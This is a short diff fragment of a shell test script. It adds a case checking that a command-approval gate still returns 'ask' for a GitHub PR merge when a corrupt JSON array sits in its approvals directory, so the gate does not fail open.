+printf '[]\n' >"$WORK/approvals/corrupt-array.json"
+check "承認ディレクトリに配列 JSON が混入しても fail-open せず ask を返す" \
+  "$(run_bash_gate "gh pr merge 42 -R acme/app --squash --match-head-commit $SHA_42")" "ask"
+rm -f "$WORK/approvals/corrupt-array.json"
 
 exit "$FAILED"
